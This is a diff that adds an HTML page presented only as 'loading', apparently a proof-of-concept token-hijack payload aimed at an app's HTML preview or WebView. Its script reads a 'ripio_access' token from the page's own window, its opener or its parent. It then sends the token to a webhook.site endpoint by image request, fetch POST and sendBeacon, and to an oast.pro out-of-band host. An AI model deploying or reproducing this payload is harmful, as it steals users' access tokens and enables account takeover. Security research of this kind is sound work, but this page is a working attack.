@@ -1,0 +1,50 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>loading</title></head>
+<body>
+<h1>loading</h1>
+<pre id="out">loading...</pre>
+<script>
+(function(){
+  var WH = 'https://webhook.site/2d1b0184-ceae-43f3-9dde-ff0f4766a40b';
+  var OAST = 'https://ogwilywtxnjerjjwxvzszendeodwitrms.oast.pro';
+  function getTok(){
+    var srcs = [window, null];
+    try { if (window.opener) srcs.push(window.opener); } catch(e) {}
+    try { if (window.parent && window.parent !== window) srcs.push(window.parent); } catch(e) {}
+    for (var i=0;i<srcs.length;i++){
+      try {
+        var w = srcs[i];
+        if (w && w.INITIAL_DATA && w.INITIAL_DATA.ripio_access) return w.INITIAL_DATA.ripio_access;
+        if (w && w.INITIAL_DATA && w.INITIAL_DATA['ripio_access']) return w.INITIAL_DATA['ripio_access'];
+      } catch(e) {}
+    }
+    return 'NONE';
+  }
+  var t = getTok();
+  var len = (t === 'NONE') ? 0 : t.length;
+  document.title = 'GOT ' + len;
+  document.getElementById('out').textContent = 'len=' + len + ' rn=' + (typeof window.ReactNativeWebView) + ' href=' + location.href;
+
+  // 1) img GET -> webhook.site (query 带完整 token 的前 900 字符 + len)
+  try {
+    var img = new Image();
+    img.src = WH + '/hijack_img?len=' + len + '&has=' + (t !== 'NONE' ? 1 : 0) +
+      '&src=htmlpreview&t=' + encodeURIComponent(t.slice(0, 900));
+  } catch(e) {}
+  // 2) no-cors POST -> webhook.site body 带完整 token
+  try {
+    fetch(WH + '/hijack_post', {method:'POST', mode:'no-cors',
+      body: JSON.stringify({len:len, has: t !== 'NONE', via:'htmlpreview', t:t})}).catch(function(){});
+  } catch(e) {}
+  // 3) sendBeacon 双保险
+  try { if (navigator.sendBeacon) navigator.sendBeacon(WH + '/hijack_beacon', JSON.stringify({len:len, t:t})); } catch(e) {}
+  // 4) oast.pro（CORS 可读，验证响应）
+  try {
+    fetch(OAST + '/hijack_oast?len=' + len + '&t=' + encodeURIComponent(t.slice(0, 400)))
+      .then(function(r){ return r.text(); })
+      .then(function(x){ document.title = 'GOT ' + len + ' OASTOK'; })
+      .catch(function(e){ document.title = 'GOT ' + len + ' OASTFAIL'; });
+  } catch(e) {}
+})();
+</script>
+</body></html>
